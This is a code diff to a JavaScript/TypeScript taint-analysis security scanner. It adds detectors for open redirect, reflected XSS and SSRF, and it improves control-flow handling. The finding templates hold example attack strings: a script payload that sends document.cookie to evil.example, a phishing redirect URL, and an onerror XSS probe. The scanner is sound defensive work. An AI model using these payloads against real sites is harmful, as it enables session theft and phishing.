+          if (!isCallback && !isSqlOrmWhereQuery && !isConstantLiteralNode(filterArg) && (mName !== 'find' || hasMongoContext)) {
             const evalRes = evaluateExpr(filterArg, curEnv);
-            const hit = getPropertyTaintOrWhole(evalRes, 'nosql');
+            // Also guard against SQL ORM `{ where: ... }` built in a variable or helper
+            const isEvaluatedSqlWhereObj =
+              evalRes.props?.has('where') &&
+              evalRes.props.size === 1 &&
+              !/\b(?:mongoose|mongodb|MongoClient)\b/i.test(sCode);
+            const hit = isEvaluatedSqlWhereObj ? null : getPropertyTaintOrWhole(evalRes, 'nosql');
             if (hit) {
               const tv = hit.taint;
               emitOnce({
@@ -1323,9 +1748,12 @@ export function runLayer3SourceToSink(
           const isHttpClient =
             calleeName === 'fetch' ||
             calleeName === 'axios' ||
+            calleeName === 'got' ||
+            calleeName === 'request' ||
+            calleeName === 'ky' ||
             (callee?.type === 'MemberExpression' &&
-              ['get', 'post', 'put', 'delete', 'request'].includes(mName || '') &&
-              /^(?:axios|http|https|got|undici)$/.test(objName));
+              ['get', 'post', 'put', 'patch', 'delete', 'head', 'request'].includes(mName || '') &&
+              /^(?:axios|http|https|got|undici|needle|superagent|request|ky)$/.test(objName));
 
           if (isHttpClient) {
             const evalRes = evaluateExpr(args[0], curEnv);
@@ -1367,6 +1795,115 @@ export function runLayer3SourceToSink(
                   { standard: 'OWASP', id: 'A10:2021', label: 'Server-Side Request Forgery' },
                 ],
                 affectedComponents: ['Outbound HTTP Client'],
+              });
+            }
+          }
+        }
+
+        // ── SINK 7b: Backend Express Open Redirect (`res.redirect(tainted)`) ──
+        if (
+          beCtx &&
+          isCall &&
+          isMember &&
+          mName === 'redirect' &&
+          /^(?:res|response|reply)$/i.test(objName) &&
+          args.length >= 1
+        ) {
+          const urlArg = args.length >= 2 && args[0].type === 'NumericLiteral' ? args[1] : args[0];
+          const evalRes = evaluateExpr(urlArg, curEnv);
+          const tainted = isUnsanitizedFor(evalRes.value, 'redirect') ? evalRes.value : null;
+          if (tainted) {
+            emitOnce({
+              ruleId: 'TAINT-OPEN-REDIRECT',
+              vulnFamily: 'open-redirect',
+              sinkKey: `redirect:res.redirect:line:${line}`,
+              title: 'Server-Side Open Redirect via `res.redirect()`',
+              description: `Untrusted request input (${tainted.sourceLabel}) controls the redirect destination passed to \`${objName}.redirect()\` without strict relative-path or origin validation.`,
+              vulnerabilityCategory: 'Open Redirect',
+              cweId: 'CWE-601',
+              owaspCategory: 'A01:2021 Broken Access Control',
+              severity: 'Medium',
+              confidence: 'High',
+              verificationStatus: 'Strong Evidence',
+              verificationRationale: `Bounded inter-procedural taint trace confirmed flow from \`${tainted.sourceLabel}\` (${tainted.sourceFile}:${tainted.sourceLine}) into \`${objName}.redirect()\` without strict allowlist or single-slash relative-path validation.`,
+              engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+              file: sFile.path,
+              line,
+              column: col,
+              evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+              taintPath: makeFinalSteps(tainted, `HTTP redirect sink (${objName}.redirect)`, sFile, line, fullSnippet),
+              perspectives: getRulePerspectives('TAINT-OPEN-REDIRECT'),
+              userFriendlyExplanation:
+                'Your server redirects users to a URL supplied in the request without verifying it belongs to your domain. Attackers can abuse your trusted link to send victims to phishing pages.',
+              technicalExplanation:
+                'Unvalidated `res.redirect()` targets accept arbitrary external URLs (`https://evil.example`) or protocol-relative URLs (`//evil.example`).',
+              attackScenario:
+                'An attacker distributes `https://yourapp.example/redirect?url=https://evil-login.example` to harvest user credentials.',
+              potentialImpact: 'Phishing, credential harvesting, and OAuth token redirection.',
+              recommendedRemediation:
+                'Validate redirect targets against a strict allowlist of trusted origins/paths or allow only relative paths matching `/^\\/(?!\\/)[^\\s]*$/`.',
+              verificationMethod:
+                'Request the route with `?url=https://example.org` and `?url=//example.org` and verify HTTP 400 is returned.',
+              references: [{ standard: 'CWE', id: 'CWE-601', label: 'URL Redirection to Untrusted Site' }],
+              affectedComponents: ['Express Redirect Handler'],
+            });
+          }
+        }
+
+        // ── SINK 7c: Backend Reflected XSS (`res.send/write/end` with HTML markup + tainted input)
+        if (
+          beCtx &&
+          isCall &&
+          isMember &&
+          (mName === 'send' || mName === 'write' || mName === 'end') &&
+          /^(?:res|response)$/i.test(objName) &&
+          args.length >= 1
+        ) {
+          const bodyArg = args[0];
+          const bodyArgText = nodeText(sCode, bodyArg);
+          const looksLikeHtmlResponse =
+            /<[a-zA-Z][a-zA-Z0-9]*[\s>\/]/.test(bodyArgText) ||
+            /text\/html/i.test(sCode);
+          if (looksLikeHtmlResponse) {
+            const evalRes = evaluateExpr(bodyArg, curEnv);
+            const tainted = isUnsanitizedFor(evalRes.value, 'html') ? evalRes.value : null;
+            if (tainted) {
+              emitOnce({
+                ruleId: 'TAINT-REFLECTED-XSS',
+                vulnFamily: 'reflected-xss',
+                sinkKey: `reflected-xss:${objName}.${mName}:line:${line}`,
+                title: `Server-Side Reflected XSS via \`${objName}.${mName}()\``,
+                description: `Untrusted request input (${tainted.sourceLabel}) is interpolated directly into an HTML HTTP response sent via \`${objName}.${mName}()\` without HTML encoding.`,
+                vulnerabilityCategory: 'Cross-Site Scripting (XSS)',
+                cweId: 'CWE-79',
+                owaspCategory: 'A03:2021 Injection',
+                severity: 'High',
+                confidence: 'High',
+                verificationStatus: 'Strong Evidence',
+                verificationRationale: `Bounded inter-procedural taint trace confirmed untrusted input \`${tainted.sourceLabel}\` (${tainted.sourceFile}:${tainted.sourceLine}) interpolated directly into HTML response \`${objName}.${mName}()\` without HTML escaping.`,
+                engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                file: sFile.path,
+                line,
+                column: col,
+                evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                taintPath: makeFinalSteps(tainted, `HTTP HTML response sink (${objName}.${mName})`, sFile, line, fullSnippet),
+                perspectives: getRulePerspectives('TAINT-REFLECTED-XSS'),
+                userFriendlyExplanation:
+                  'Your server inserts user input straight into an HTML page response without escaping `<` and `>`. Attackers can craft links that run malicious JavaScript inside visitors’ browsers.',
+                technicalExplanation:
+                  'Interpolating untrusted request parameters into raw HTML sent by Express `res.send()`/`res.write()` without entity encoding enables reflected XSS.',
+                attackScenario:
+                  'An attacker sends a victim a link containing `?q=<script>fetch("https://evil.example/?c="+document.cookie)</script>`.',
+                potentialImpact: 'Client-side script execution, session hijacking, and unauthorized user actions.',
+                recommendedRemediation:
+                  'Escape HTML entities (`escapeHtml()` / `he.encode()`), return structured JSON via `res.json()`, or render through an auto-escaping template engine.',
+                verificationMethod:
+                  'Supply `<img src=x onerror=alert(1)>` in the parameter and confirm the HTML response encodes `<` and `>` as `&lt;` and `&gt;`.',
+                references: [
+                  { standard: 'CWE', id: 'CWE-79', label: 'Improper Neutralization of Input During Web Page Generation (XSS)' },
+                  { standard: 'OWASP', id: 'A03:2021', label: 'Injection' },
+                ],
+                affectedComponents: ['Express HTTP Response Handler'],
               });
             }
           }
@@ -1484,10 +2021,16 @@ export function runLayer3SourceToSink(
             }
             if (htmlExpr) {
               const evalRes = evaluateExpr(htmlExpr, curEnv);
+              const line = nodeLine(n);
+              const col = nodeCol(n);
+              const isProvenSafeHtml = Boolean(
+                evalRes.provenHtmlSanitized || evalRes.value?.sanitizedFor.has('html'),
+              );
+              if (isProvenSafeHtml) {
+                provenSanitizedDomSinks.add(`${curFile.path}:${line}`);
+              }
               const tainted = isUnsanitizedFor(evalRes.value, 'html') ? evalRes.value : null;
               if (tainted) {
-                const line = nodeLine(n);
-                const col = nodeCol(n);
                 emitOnce({
                   ruleId: 'TAINT-DOM-XSS',
                   vulnFamily: 'dom-xss',
@@ -1539,6 +2082,11 @@ export function runLayer3SourceToSink(
           const prop = getMemberName(left);
           const objText = nodeText(curCode, left.object as AstNode);
 
+          if (prop === 'innerHTML' || prop === 'outerHTML') {
+            if (rightEval.provenHtmlSanitized || rightEval.value?.sanitizedFor.has('html')) {
+              provenSanitizedDomSinks.add(`${curFile.path}:${line}`);
+            }
+          }
           if ((prop === 'innerHTML' || prop === 'outerHTML') && isUnsanitizedFor(rightEval.value, 'html')) {
             const tv = rightEval.value;
             emitOnce({
@@ -1647,6 +2195,11 @@ export function runLayer3SourceToSink(
             } else {
               curEnv.props.delete(varName);
             }
+            if (rightEval.provenHtmlSanitized || rightEval.value?.sanitizedFor.has('html')) {
+              curEnv.provenHtmlSanitizedVars.add(varName);
+            } else {
+              curEnv.provenHtmlSanitizedVars.delete(varName);
+            }
           }
         } else if (left.type === 'MemberExpression') {
           const obj = left.object as AstNode | undefined;
@@ -1702,6 +2255,11 @@ export function runLayer3SourceToSink(
             curEnv.props.set(pattern.name, evalRes.props);
           } else {
             curEnv.props.delete(pattern.name);
+          }
+          if (evalRes.provenHtmlSanitized || evalRes.value?.sanitizedFor.has('html')) {
+            curEnv.provenHtmlSanitizedVars.add(pattern.name);
+          } else {
+            curEnv.provenHtmlSanitizedVars.delete(pattern.name);
           }
         } else if (pattern.type === 'ObjectPattern') {
           for (const p of (pattern.properties as AstNode[] | undefined) || []) {
@@ -1777,6 +2335,17 @@ export function runLayer3SourceToSink(
                 curEnv.relativePathOf.set(id.name, String((init.arguments[1] as AstNode).name));
               }
 
+              // Track local closure arrow/function expressions (`const searchCriteria = () => ...`)
+              if (
+                id?.type === 'Identifier' &&
+                typeof id.name === 'string' &&
+                (init.type === 'ArrowFunctionExpression' || init.type === 'FunctionExpression') &&
+                init.body
+              ) {
+                curEnv.localFns.set(id.name, init);
+                continue;
+              }
+
               const evalRes = evaluateExpr(init, curEnv);
               bindPattern(id, evalRes, curEnv, nodeLine(decl), nodeText(curCode, decl).slice(0, 140));
             }
@@ -1821,31 +2390,34 @@ export function runLayer3SourceToSink(
               );
             }
 
-            // Early-return / throw guard: `if (!safe.startsWith(base + path.sep)) return res.status(403).end();`
-            // Applies guard to the REMAINDER of the current block!
-            if (stmtAlwaysExits(consequent)) {
-              for (const g of guards) {
-                if (g.negated) {
-                  applyGuardToEnv(curEnv, g);
-                }
-              }
-            } else if (stmtAlwaysExits(alternate)) {
-              for (const g of guards) {
-                if (!g.negated) {
-                  applyGuardToEnv(curEnv, g);
-                }
-              }
+            const consExits = stmtAlwaysExits(consequent);
+            const altExits = alternate ? stmtAlwaysExits(alternate) : false;
+
+            // Control-flow join across non-exiting branches (preserves branch reassignments AND early-return guards!)
+            if (consExits && !altExits) {
+              mergeBranchEnvs(curEnv, [altEnv]);
+            } else if (!consExits && altExits) {
+              mergeBranchEnvs(curEnv, [consEnv]);
+            } else if (!consExits && !altExits) {
+              mergeBranchEnvs(curEnv, [consEnv, altEnv]);
             }
           } else if (stmt.type === 'BlockStatement') {
             processStatements((stmt.body as AstNode[] | undefined) || [], curEnv);
           } else if (stmt.type === 'TryStatement') {
+            const preTryEnv = cloneEnv(curEnv);
+            const tryEnv = cloneEnv(curEnv);
             if (stmt.block) {
-              processStatements(((stmt.block as AstNode).body as AstNode[] | undefined) || [], curEnv);
+              processStatements(((stmt.block as AstNode).body as AstNode[] | undefined) || [], tryEnv);
             }
             const handler = stmt.handler as AstNode | undefined;
+            const nonExitingTryBranches: TaintEnv[] = [tryEnv];
             if (handler?.body) {
-              processStatements(((handler.body as AstNode).body as AstNode[] | undefined) || [], cloneEnv(curEnv));
+              const catchEnv = cloneEnv(preTryEnv);
+              mergeBranchEnvs(catchEnv, [preTryEnv, tryEnv]);
+              processStatements(((handler.body as AstNode).body as AstNode[] | undefined) || [], catchEnv);
+              nonExitingTryBranches.push(catchEnv);
             }
+            mergeBranchEnvs(curEnv, nonExitingTryBranches);
             if (stmt.finalizer) {
               processStatements(((stmt.finalizer as AstNode).body as AstNode[] | undefined) || [], curEnv);
             }
@@ -1866,14 +2438,44 @@ export function runLayer3SourceToSink(
             const arg = stmt.argument as AstNode | undefined;
             if (arg) {
               const retEval = evaluateExpr(arg, curEnv);
+              const isSafeHtmlRet = Boolean(
+                retEval.provenHtmlSanitized || retEval.value?.sanitizedFor.has('html'),
+              );
+              if (!isSafeHtmlRet && !isConstantLiteralNode(arg)) {
+                sawUnsanitizedReturn = true;
+              }
               if (retEval.value || (retEval.props && retEval.props.size > 0)) {
-                returnResult = retEval;
+                returnResult = {
+                  value: retEval.value && returnResult.value
+                    ? joinTaintValues(returnResult.value, retEval.value)
+                    : retEval.value || returnResult.value,
+                  props: retEval.props || returnResult.props,
+                  provenHtmlSanitized: !sawUnsanitizedReturn && isSafeHtmlRet ? true : undefined,
+                };
+              } else if (isSafeHtmlRet && !sawUnsanitizedReturn && !returnResult.value) {
+                returnResult = { value: null, provenHtmlSanitized: true };
               }
               checkJsxSinksInNode(arg, curEnv);
             }
           } else if (stmt.type === 'SwitchStatement') {
-            for (const c of (stmt.cases as AstNode[] | undefined) || []) {
-              processStatements((c.consequent as AstNode[] | undefined) || [], cloneEnv(curEnv));
+            const cases = (stmt.cases as AstNode[] | undefined) || [];
+            const caseEnvs: TaintEnv[] = [];
+            let hasDefault = false;
+            for (const c of cases) {
+              if (!c.test) hasDefault = true;
+              const cEnv = cloneEnv(curEnv);
+              const cStmts = (c.consequent as AstNode[] | undefined) || [];
+              processStatements(cStmts, cEnv);
+              const lastStmt = cStmts[cStmts.length - 1];
+              if (!stmtAlwaysExits(lastStmt)) {
+                caseEnvs.push(cEnv);
+              }
+            }
+            if (!hasDefault) {
+              caseEnvs.push(cloneEnv(curEnv));
+            }
+            if (caseEnvs.length > 0) {
+              mergeBranchEnvs(curEnv, caseEnvs);
             }
           }
 
@@ -1889,17 +2491,30 @@ export function runLayer3SourceToSink(
       } else {
         // Expression-bodied arrow function: `const f = (x) => x.trim()`
         const ev = evaluateExpr(bodyNode, env);
-        if (ev.value || (ev.props && ev.props.size > 0)) {
+        if (ev.value || (ev.props && ev.props.size > 0) || ev.provenHtmlSanitized) {
           returnResult = ev;
         }
         checkJsxSinksInNode(bodyNode, env);
       }
 
+      if (sawUnsanitizedReturn) {
+        returnResult.provenHtmlSanitized = undefined;
+      }
+
       return returnResult;
     };
 
+    // Build quick reverse map from method AST node -> ownerObject name so `this.method(...)` resolves cleanly
+    const ownerByMethodNode = new Map<AstNode, string>();
+    for (const [ownerName, methodMap] of mod.methodsByOwner.entries()) {
+      for (const fn of methodMap.values()) {
+        ownerByMethodNode.set(fn.node, ownerName);
+      }
+    }
+
     // Analyze every route handler, event listener, React component, and top-level function in this module
     walkAst(mod.ast, (node) => {
+      if (isBudgetExhausted(budget)) return;
       if (
         node.type === 'FunctionDeclaration' ||
         node.type === 'FunctionExpression' ||
@@ -1910,33 +2525,129 @@ export function runLayer3SourceToSink(
         const body = node.body as AstNode | undefined;
         if (!body) return;
 
-        // Seed React component props or event parameters if appropriate
+        // Seed destructured Express Request parameters: `({ params, query, body }: Request, res: Response) => ...`
         const scopeEnv = createEmptyEnv();
+        if (allowBackend) {
+          const fnParams = (node.params as AstNode[] | undefined) || [];
+          const firstParam = fnParams[0];
+          const secondParam = fnParams[1];
+          const secondParamName =
+            secondParam?.type === 'Identifier' ? String(secondParam.name) : '';
+          const firstParamText = firstParam ? nodeText(file.content, firstParam) : '';
+          const looksLikeExpressHandler =
+            firstParam?.type === 'ObjectPattern' &&
+            (/^(?:res|response|reply)$/i.test(secondParamName) || /:\s*Request\b/.test(firstParamText));
+
+          if (looksLikeExpressHandler) {
+            const untrustedReqKeys = new Set(['body', 'query', 'params', 'headers', 'cookies']);
+            for (const prop of (firstParam.properties as AstNode[] | undefined) || []) {
+              if (prop.type !== 'ObjectProperty') continue;
+              const keyName = String(
+                (prop.key as AstNode | undefined)?.name || getStringValue(prop.key as AstNode) || '',
+              );
+              if (!untrustedReqKeys.has(keyName)) continue;
+              const valNode = prop.value as AstNode | undefined;
+              const target =
+                valNode?.type === 'AssignmentPattern' ? (valNode.left as AstNode) : valNode;
+              if (target?.type === 'Identifier' && typeof target.name === 'string') {
+                scopeEnv.vars.set(
+                  target.name,
+                  makeSourceTaint(
+                    `req.${keyName}`,
+                    file,
+                    nodeLine(prop),
+                    firstParamText.slice(0, 120),
+                  ),
+                );
+              }
+            }
+          }
+        }
+
         const fnId = (node.id as AstNode | undefined)?.name
           ? `${file.path}::${String((node.id as AstNode).name)}`
           : `${file.path}::anon@${nodeLine(node)}`;
+        const enclosingOwner = ownerByMethodNode.get(node);
 
-        analyzeBody(mod, body, scopeEnv, 0, new Set([fnId]), allowFrontend, allowBackend);
+        analyzeBody(mod, body, scopeEnv, 0, new Set([fnId]), allowFrontend, allowBackend, enclosingOwner);
       }
     });
 
     // Also analyze top-level module statements (e.g., standalone frontend scripts outside functions)
-    const program = mod.ast.program as AstNode | undefined;
-    const topStmts = ((program?.body as AstNode[] | undefined) || []).filter(
-      (s) =>
-        s.type !== 'FunctionDeclaration' &&
-        s.type !== 'ClassDeclaration' &&
-        s.type !== 'ImportDeclaration',
-    );
-    if (topStmts.length > 0) {
-      const topBlock: AstNode = { type: 'BlockStatement', body: topStmts };
-      analyzeBody(mod, topBlock, createEmptyEnv(), 0, new Set([`${file.path}::<module>`]), allowFrontend, allowBackend);
+    if (!isBudgetExhausted(budget)) {
+      const program = mod.ast.program as AstNode | undefined;
+      const topStmts = ((program?.body as AstNode[] | undefined) || []).filter(
+        (s) =>
+          s.type !== 'FunctionDeclaration' &&
+          s.type !== 'ClassDeclaration' &&
+          s.type !== 'ImportDeclaration',
+      );
+      if (topStmts.length > 0) {
+        const topBlock: AstNode = { type: 'BlockStatement', body: topStmts };
+        analyzeBody(mod, topBlock, createEmptyEnv(), 0, new Set([`${file.path}::<module>`]), allowFrontend, allowBackend);
+      }
     }
   };
 
   for (const mod of graph.allModules) {
+    if (isBudgetExhausted(budget)) break;
     analyzeModule(mod);
   }
+  const taintDurationMs = Math.max(0, Date.now() - taintStartMs);
 
-  return { detections, filesAnalyzed };
+  // Cross-File Express Route & Object-Level Authorization (BOLA / IDOR) Analysis
+  const authStartMs = Date.now();
+  let authDetectionsProduced = 0;
+  if (mode !== 'frontend' && !budget.cancelled && !isBudgetExhausted(budget)) {
+    const authDetections = runCrossFileAuthorizationAnalysis(graph);
+    authDetectionsProduced = authDetections.length;
+    for (const det of authDetections) {
+      emitOnce(det);
+    }
+  }
+  const authAnalysisDurationMs = Math.max(0, Date.now() - authStartMs);
+
+  // Merge any budget exhaustions recorded during graph lookups (e.g. re-export depth cap)
+  for (const r of graph.metrics.budgetExhaustedReasons) {
+    recordRuntimeBudget(budget, r);
+  }
+
+  const limitations: string[] = [];
+  if (budget.budgetExhaustedReasons.length > 0) {
+    limitations.push(
+      `Cross-file analysis budget reached: ${budget.budgetExhaustedReasons.join('; ')}.`,
+    );
+  }
+  if (graph.metrics.unresolvedLocalImports > 0) {
+    const sampleNote =
+      graph.metrics.unresolvedImportSamples.length > 0
+        ? ` (e.g. ${graph.metrics.unresolvedImportSamples.slice(0, 3).join(', ')})`
+        : '';
+    limitations.push(
+      `${graph.metrics.unresolvedLocalImports} local/aliased import(s) could not be resolved in the ingested file set${sampleNote}; data flows through unresolved modules were not traced.`,
+    );
+  }
+
+  const metrics: Layer3CrossFileMetrics = {
+    ...graph.metrics,
+    budgetExhaustedReasons: [...budget.budgetExhaustedReasons],
+    cancelled: budget.cancelled || graph.metrics.cancelled,
+    taintDurationMs,
+    authAnalysisDurationMs,
+    totalDurationMs: Math.max(0, Date.now() - totalStartMs),
+    callEdgesTraversed: budget.callInvocations,
+    crossFileCallEdgesTraversed: budget.crossFileCallInvocations,
+    taintStepsEvaluated: budget.taintStepsEvaluated,
+    functionsAnalyzed: budget.functionsAnalyzed,
+    flowsSkippedDueToBudgets: budget.flowsSkippedDueToBudgets,
+    authDetectionsProduced,
+  };
+
+  return {
+    detections,
+    filesAnalyzed,
+    metrics,
+    limitations,
+    provenSanitizedDomSinks: Array.from(provenSanitizedDomSinks),
+  };
 }
